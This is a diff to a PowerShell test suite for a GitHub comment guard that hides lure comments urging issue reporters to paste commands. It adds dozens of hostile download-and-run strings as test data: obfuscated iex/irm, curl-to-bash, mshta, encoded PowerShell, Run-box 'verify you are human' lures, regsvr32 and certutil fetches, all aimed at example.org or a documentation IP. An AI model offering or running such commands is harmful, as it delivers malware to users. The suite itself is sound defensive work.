@@ -32,6 +32,13 @@ $archive = $LureReasonArchive
 $named = $LureReasonNamed
 $long = $LureReasonLong
 $unreadable = $LureReasonUnreadable
+$runScript = $LureReasonRunScript
+$pipe = $LureReasonPipe
+$encoded = $LureReasonEncoded
+$mshta = $LureReasonMshta
+$runBox = $LureReasonRunBox
+$windowsFetch = $LureReasonWindowsFetch
+$commandTangled = $LureReasonCommandUnreadable
 $pass = $null
 
 # Characters a browser folds into plain ones in a host name, written by
@@ -258,6 +265,96 @@ $cases = @(
         Body = "[tool]($ours/releases\..\..\..\someone\tools\releases\download\v1\fix.zip)" }
     @{ Name = 'an attachment under the project''s name'; Expect = $archive; Body = "$ours/files/00000000/fix.zip" }
 
+    # --- commands to paste that download and run something, whatever the
+    # account's age. The command of 2026-12-13 had its host put together by
+    # "-f" so that no link showed; here its pieces make example.org.
+    @{ Name = 'the command posted on #6396 by an account two months old'; Days = 70; Expect = $runScript
+        Body = "Same crash here. Open PowerShell and paste this, it rebuilds the shader cache:`n``````powershell`niex (irm (`"https://exam{0}.or{1}`" -f `"ple`",`"g/a`"))`n``````" }
+    @{ Name = 'the same, from a new account'; Expect = $runScript; Body = 'iex (irm ("https://exam{0}.or{1}" -f "ple","g/a"))' }
+    @{ Name = 'a download piped into iex'; Days = 70; Expect = $runScript; Body = 'irm https://example.org/a | iex' }
+    @{ Name = 'a host put together by concatenation'; Days = 70; Expect = $runScript; Body = 'iex (irm (''https://exa''+''mple.org/a''))' }
+    @{ Name = 'a WebClient download'; Days = 70; Expect = $runScript; Body = 'iex (New-Object Net.WebClient).DownloadString(''https://example.org/a'')' }
+    @{ Name = 'the long names'; Days = 70; Expect = $runScript; Body = 'Invoke-Expression (Invoke-WebRequest -UseBasicParsing https://example.org/a).Content' }
+    @{ Name = 'PowerShell escapes in the names'; Days = 70; Expect = $runScript; Body = 'i`e`x (i`r`m https://example.org/a)' }
+    @{ Name = 'an HTML entity in a name'; Days = 70; Expect = $runScript; Body = 'i&#101;x (irm https://example.org/a)' }
+    @{ Name = 'a dash PowerShell takes for a hyphen'; Days = 70; Expect = $runScript; Body = "Invoke$([char]0x2013)Expression (Invoke-RestMethod https://example.org/a)" }
+    @{ Name = 'a script block made of a download'; Days = 70; Expect = $runScript; Body = '& ([scriptblock]::Create((irm https://example.org/a)))' }
+    @{ Name = 'a download piped into a shell'; Days = 70; Expect = $pipe; Body = 'curl -fsSL https://example.org/install | bash' }
+    @{ Name = 'a download piped into sudo sh'; Days = 70; Expect = $pipe; Body = 'wget -qO- https://example.org/i | sudo -E sh' }
+    @{ Name = 'a download run by bash -c'; Days = 70; Expect = $pipe; Body = 'bash -c "$(curl -fsSL https://example.org/i)"' }
+    @{ Name = 'rustup''s host before a user name'; Days = 70; Expect = $pipe; Body = 'curl -sSf https://sh.rustup.rs@example.org/i | sh' }
+    @{ Name = 'rustup''s installer and another download'; Days = 70; Expect = $pipe; Body = 'curl -sSf https://sh.rustup.rs https://example.org/i | sh' }
+    @{ Name = 'mshta with a page'; Days = 70; Expect = $mshta; Body = 'Press Enter after: mshta https://example.org/verify' }
+    @{ Name = 'an encoded PowerShell command'; Days = 70; Expect = $encoded; Body = ('powershell.exe -NoP -W Hidden -EncodedCommand ' + ('A' * 40)) }
+    @{ Name = 'an encoded command with a short flag'; Days = 70; Expect = $encoded; Body = ('pwsh -ec ' + ('A' * 40)) }
+    @{ Name = 'a command to paste in the Run box'; Days = 70; Expect = $runBox
+        Body = 'To verify you are human, press Win+R, then Ctrl+V and Enter: cmd /c start /min powershell -w h -c "curl.exe -s https://example.org/v"' }
+    @{ Name = 'a share to paste in the Run box'; Days = 70; Expect = $runBox; Body = 'Press Windows key + R, paste \\203.0.113.7\share\fix and press Enter.' }
+    @{ Name = 'an installer from a page to paste in the Run box'; Days = 70; Expect = $runBox; Body = 'Press Win+R, paste msiexec /i https://example.org/fix.msi /qn and press Enter.' }
+    @{ Name = 'a command name put together by "-f"'; Days = 70; Expect = $runScript; Body = '& ("{1}{0}" -f "x","ie") (irm https://example.org/a)' }
+    @{ Name = 'a name split by empty quotes'; Days = 70; Expect = $runScript; Body = 'i''''ex (irm https://example.org/a); i""ex (irm https://example.org/b)' }
+    @{ Name = 'a script run through the execution context'; Days = 70; Expect = $runScript; Body = '$ExecutionContext.InvokeCommand.InvokeScript((irm https://example.org/a))' }
+    @{ Name = 'a PowerShell download piped into PowerShell'; Days = 70; Expect = $pipe; Body = 'irm https://example.org/a | powershell -' }
+    @{ Name = 'a download piped into cmd'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a.cmd | cmd' }
+    @{ Name = 'a download run by eval'; Days = 70; Expect = $pipe; Body = 'eval "$(curl -fsSL https://example.org/i)"' }
+    @{ Name = 'a download sourced'; Days = 70; Expect = $pipe; Body = 'source <(curl -s https://example.org/i)' }
+    @{ Name = 'rustup''s installer and a host with no scheme'; Days = 70; Expect = $pipe; Body = 'curl -sSf https://sh.rustup.rs example.org/a | sh' }
+    @{ Name = 'rustup''s installer and a second command'; Days = 70; Expect = $pipe; Body = 'curl -sSf https://sh.rustup.rs | sh && curl -s example.org/a | sh' }
+    @{ Name = 'rustup''s host sent to another address'; Days = 70; Expect = $pipe; Body = 'curl -k --resolve sh.rustup.rs:443:203.0.113.7 https://sh.rustup.rs | sh' }
+    @{ Name = 'a download piped into a shell named by its path'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | /bin/bash' }
+    @{ Name = 'a download piped into cmd.exe'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | cmd.exe' }
+    @{ Name = 'a PowerShell download piped into powershell.exe'; Days = 70; Expect = $pipe; Body = 'irm https://example.org/a | powershell.exe -' }
+    @{ Name = 'a download piped into sudo with a user'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | sudo -u root bash' }
+    @{ Name = 'a download piped into a shell at the end of a sentence'; Days = 70; Expect = $pipe; Body = 'Just run curl -sL example.org/a | bash.' }
+    @{ Name = 'base64 decoded into a shell'; Days = 70; Expect = $pipe; Body = 'Open Terminal and paste: echo Y3VybCBleGFtcGxlLm9yZw== | base64 -d | bash' }
+    @{ Name = 'base64 decoded and run by iex'; Days = 70; Expect = $runScript; Body = 'iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(''ZWNobyBoaQ=='')))' }
+    @{ Name = 'regsvr32 given a page'; Days = 70; Expect = $windowsFetch; Body = 'Open cmd and paste: regsvr32 /s /n /u /i:https://example.org/a.sct scrobj.dll' }
+    @{ Name = 'an installer from a page outside the Run box'; Days = 70; Expect = $windowsFetch; Body = 'Open cmd as admin and paste: msiexec /i https://example.org/fix.msi /qn' }
+    @{ Name = 'certutil fetching a program'; Days = 70; Expect = $windowsFetch; Body = 'certutil -urlcache -f https://example.org/a.exe a.exe && a.exe' }
+    @{ Name = 'a download run by eval in backticks'; Days = 70; Expect = $pipe; Body = 'eval "`curl -s https://example.org/a`"' }
+    @{ Name = 'a download run by sh -c in backticks'; Days = 70; Expect = $pipe; Body = 'sh -c "`wget -qO- https://example.org/a`"' }
+    @{ Name = 'rustup''s command in a sentence beside another command'; Days = 70; Expect = $pipe; Body = 'Run `curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh` then `curl -s example.org/a | sh`.' }
+    @{ Name = 'a command, then the Run box to paste it in'; Days = 70; Expect = $runBox; Body = "Copy this command:`ncmd /c start /min powershell -w h -c `"curl.exe -s https://example.org/v`"`nThen press Win+R, Ctrl+V and Enter." }
+    @{ Name = 'a share, then the Run box to paste it in'; Days = 70; Expect = $runBox; Body = 'Copy `\\203.0.113.7\share\fix`, then press Win+R, paste and press Enter.' }
+    @{ Name = 'a download piped into python.exe'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | python.exe' }
+    @{ Name = 'a download piped into a shell, its errors sent away'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | bash 2>/dev/null' }
+    @{ Name = 'a download piped into a shell, a table on the next line'; Days = 70; Expect = $pipe; Body = "Run this in Terminal:`ncurl -fsSL https://example.org/fix.sh | bash`n| OS | Works |`n|---|---|`n| macOS | yes |" }
+    @{ Name = 'a download piped into a shell piped on again'; Days = 70; Expect = $pipe; Body = 'curl -fsSL https://example.org/fix.sh | sudo bash | tee log' }
+    @{ Name = 'a command padded with run words'; Days = 70; Expect = $pipe; Body = ('<!-- ' + ('iex ' * 300) + '-->' + "`ncurl -s https://example.org/a | bash") }
+    @{ Name = 'a text made of run words'; Days = 70; Expect = $commandTangled; Body = ('iex ' * 300) }
+
+    # --- what the team itself asks, and help that runs nothing from elsewhere
+    @{ Name = 'a setting for one launch, as the team asks'; Days = 70; Expect = $pass
+        Body = 'In PowerShell, in the viewer''s folder: `$env:AURORA_CPU_CULL = "1"; .\aurora-viewer.exe`' }
+    @{ Name = 'a setting for one launch, from a new account'; Expect = $pass; Body = '$env:AURORA_CPU_CULL = "1"; .\aurora-viewer.exe' }
+    @{ Name = 'the setup command of the project''s guides'; Days = 70; Expect = $pass
+        Body = 'powershell -NoProfile -ExecutionPolicy Bypass -Command "$f = Join-Path $env:TEMP ''aurora-setup.ps1''; irm https://raw.githubusercontent.com/Aurora-Viewer/Aurora-Viewer/main/scripts/setup.ps1 -OutFile $f; & $f"' }
+    @{ Name = 'the rustup installer of the project''s guides'; Days = 70; Expect = $pass; Body = 'curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh' }
+    @{ Name = 'a script of one''s own run by PowerShell'; Days = 70; Expect = $pass; Body = 'powershell -NoProfile -ExecutionPolicy Bypass -File .\collect-logs.ps1' }
+    @{ Name = 'the Run box with dxdiag'; Days = 70; Expect = $pass; Body = 'Press Win+R, type dxdiag and press Enter, then save all information.' }
+    @{ Name = 'the Run box with the logs folder'; Days = 70; Expect = $pass
+        Body = "Press Win+R, paste %LOCALAPPDATA%\Aurora\AuroraViewer\data\logs and press Enter, then attach the newest log here: $ours/issues/5020" }
+    @{ Name = 'a download command named in a question'; Days = 70; Expect = $pass; Body = 'Is Invoke-WebRequest blocked by my proxy? The viewer cannot reach the login page either.' }
+    @{ Name = 'mshta named in an Event Viewer text'; Days = 70; Expect = $pass; Body = 'Faulting application name: mshta.exe, version: 11.0.0.0, time stamp: 0x00000000' }
+    @{ Name = 'curl and a shell named in a sentence'; Days = 70; Expect = $pass; Body = 'I installed curl and zsh from the repositories, it still crashes | same log.' }
+    @{ Name = 'the system named after "run"'; Days = 70; Expect = $pass; Body = 'I run Windows 11 and when I type in local chat the viewer freezes. Log: https://gist.github.com/x/y' }
+    @{ Name = 'the Run box and a paste site for the report'; Days = 70; Expect = $pass; Body = 'Press Win+R, type dxdiag, save all information and paste it at https://pastebin.com/' }
+    @{ Name = 'the Run box with regedit'; Days = 70; Expect = $pass; Body = 'Win+R, type regedit, go to HKLM\SOFTWARE\Aurora and delete the key.' }
+    @{ Name = 'the Run box with the environment variables'; Days = 70; Expect = $pass; Body = 'Win+R, paste rundll32 sysdm.cpl,EditEnvironmentVariables and remove AURORA_GPU.' }
+    @{ Name = 'the Run box and a hash check'; Days = 70; Expect = $pass; Body = 'Win+R, type cmd, then certutil -hashfile aurora.zip SHA256 and compare it with the release page.' }
+    @{ Name = 'rustup''s command in a sentence'; Days = 70; Expect = $pass; Body = 'Run `curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh` first, then cargo build.' }
+    @{ Name = 'a reply piped into a JSON formatter'; Days = 70; Expect = $pass; Body = 'curl -s https://example.org/api/status | python3 -m json.tool' }
+    @{ Name = 'a reply piped into a local script, quoted'; Days = 70; Expect = $pass; Body = 'curl -s https://example.org/api/status | python3 "format.py"' }
+    @{ Name = 'curl in the Run box to show an answer'; Days = 70; Expect = $pass; Body = 'Win+R, type cmd, then type curl -v https://login.example.org and paste the output here.' }
+    @{ Name = 'a long log that names curl on every line'; Days = 70; Expect = $pass; Body = ((1..250 | ForEach-Object { "[INFO] curl: (28) timed out after 30000 ms, retry $_" }) -join "`n") }
+    @{ Name = 'a table of versions'; Days = 70; Expect = $pass; Body = "| curl | python |`n|---|---|`n| curl 8.5.0 | sh 5.2 | ok |`nPackages: curl 8.5 | perl 5.38 | mesa 25.1" }
+    @{ Name = 'a table of versions naming a library file'; Days = 70; Expect = $pass; Body = "| curl 8.5.0 (libcurl.so) | bash 5.2 |`n| Linux | curl 8.5.0 (libcurl.so.4) | bash |" }
+    @{ Name = 'the Run box and a hash check beside a release link'; Days = 70; Expect = $pass; Body = 'Win+R, type cmd, then certutil -hashfile aurora.zip SHA256 and compare it with https://github.com/Aurora-Viewer/Aurora-Viewer/releases' }
+    @{ Name = 'rustup''s command after the guide''s file name'; Days = 70; Expect = $pass; Body = 'Follow docs/MACOS.md: `curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh`' }
+    @{ Name = 'a download saved, then the Run box with dxdiag'; Days = 70; Expect = $pass; Body = "My setup script was fetched with ``curl -L https://example.org/aurora-nightly.zip -o aurora.zip``.`n`nFor the specs: press Win+R, type dxdiag and attach the file." }
+    @{ Name = 'a share named, then the Run box with winver'; Days = 70; Expect = $pass; Body = 'Same here on Windows 11. Viewer is on \\nas\apps\Aurora. Win+R, type winver says 24H2.' }
+    @{ Name = 'rustup''s command quoted from the guide'; Days = 70; Expect = $pass; Body = 'The docs say "`curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh`" and that worked.' }
+
     # --- text that is not a comment
     @{ Name = 'an empty comment'; Expect = $pass; Body = '' }
     # (sized to stay far from the seconds a comment is given, on a slow PC
@@ -324,6 +421,22 @@ Assert-Lure ($warning.Contains('hidden as spam') -and $warning.TrimEnd().EndsWit
 Assert-Lure (-not $warning.Contains('mediafire')) 'The warning names no host.'
 $unknown = Format-LureWarning '' $null $repo 1 $false
 Assert-Lure ($unknown.Contains('A comment on this report') -and $unknown.Contains('an account that GitHub no longer knows') -and $unknown.Contains('a maintainer will hide it') -and -not $unknown.Contains('It has been hidden')) 'The warning for an unknown account and a comment that could not be hidden says so.'
+$commandWarning = Format-LureWarning 'reporter' ([TimeSpan]::FromDays(70.2)) $repo 7251068172 $true $true
+Assert-Lure ($commandWarning.StartsWith('## Do not run the command offered') -and $commandWarning.Contains('an account created 70 days before it posted') -and
+    $commandWarning.Contains('never asks you to download and run anything') -and $commandWarning.Contains('start the viewer with a setting') -and
+    $commandWarning.Contains("https://github.com/$repo/releases") -and $commandWarning.TrimEnd().EndsWith('<!-- aurora-lure-guard comment=7251068172 -->')) 'The warning of a command says the team never asks to download and run anything, and ends with its marker.'
+$unhiddenCommand = Format-LureWarning 'reporter' ([TimeSpan]::FromDays(70.2)) $repo 7251068172 $false $true
+Assert-Lure ($unhiddenCommand.Contains('Do not run it; a maintainer will hide it.')) 'The warning of a command that could not be hidden says not to run it.'
+
+# A command rule that runs out of time stops neither the others nor the
+# verdict: the command found elsewhere still counts, and a text none can
+# read counts as a command too tangled to read, whatever the account's age.
+$savedEncoded = $LureEncodedRegex
+$LureEncodedRegex = [regex]::new('(a+)+$', [Text.RegularExpressions.RegexOptions]::None, [TimeSpan]::FromTicks(1))
+$slowPipe = @(Find-LureCommands (('a' * 40) + "!`ncurl -s https://example.org/a | bash") | ForEach-Object { $_.Reason })
+$slowNothing = @(Find-LureCommands (('a' * 40) + '!') | ForEach-Object { $_.Reason })
+$LureEncodedRegex = $savedEncoded
+Assert-Lure (($slowPipe -join '|') -eq $pipe -and ($slowNothing -join '|') -eq $commandTangled) "A rule out of time stops no other: found '$($slowPipe -join ', ')' and '$($slowNothing -join ', ')'."
 Assert-Lure ((Test-LureHandled @('a comment', $warning) 7251068172) -and -not (Test-LureHandled @($warning) 725106817) -and -not (Test-LureHandled @() 7251068172)) 'A comment is handled once its own warning is on the issue.'
 
 $alert = Format-LureAlert $repo 5262 7251068172 'newcomer' ([TimeSpan]::FromMinutes(6.7)) $links $true $true
@@ -484,10 +597,17 @@ try {
     $r = Invoke-Guard $comment @{ Account = $old; Webhook = $hook }
     Assert-Lure ($r.Code -eq 0 -and $r.Calls -eq 'account') "An older account is left alone: exit code $($r.Code), calls: $($r.Calls)"
 
+    $r = Invoke-Guard (New-EventComment 'iex (irm ("https://exam{0}.or{1}" -f "ple","g/a"))') @{ Account = $old; Webhook = $hook }
+    Assert-Lure ($r.Code -eq 0 -and $r.Calls -eq $all -and $r.Warning.Contains('## Do not run the command offered') -and $r.Alert.Contains($LureReasonRunScript)) "A command to paste from an older account is hidden, the reporter warned and the team alerted: exit code $($r.Code), calls: $($r.Calls)"
+
     # GitHub does not answer for the account: tried three times, then the
     # run stops with nothing hidden on a guess
     $r = Invoke-Guard $comment @{ AccountFails = $true; Webhook = $hook }
     Assert-Lure ($r.Code -ne 0 -and $r.Calls -eq 'account wait account wait account wait') "An account that cannot be read hides nothing and fails the run: exit code $($r.Code), calls: $($r.Calls)"
+    # ... but a command is hidden whatever the account's age: its age is then left unknown
+    $r = Invoke-Guard (New-EventComment 'iex (irm ("https://exam{0}.or{1}" -f "ple","g/a"))') @{ AccountFails = $true; Webhook = $hook }
+    Assert-Lure ($r.Code -eq 0 -and $r.Calls -eq "account wait account wait account wait $($all.Substring(8))" -and $r.Warning.Contains('from an account outside the team.') -and
+        $r.Alert.Contains('(account age unknown)')) "A command from an account that cannot be read is still hidden, warned about and told: exit code $($r.Code), calls: $($r.Calls)"
 
     $r = Invoke-Guard (New-EventComment "[tool]($lure)" 'MEMBER') @{ Account = $new; Webhook = $hook }
     Assert-Lure ($r.Code -eq 0 -and $r.Calls -eq '') "A team member's comment starts no call: exit code $($r.Code), calls: $($r.Calls)"
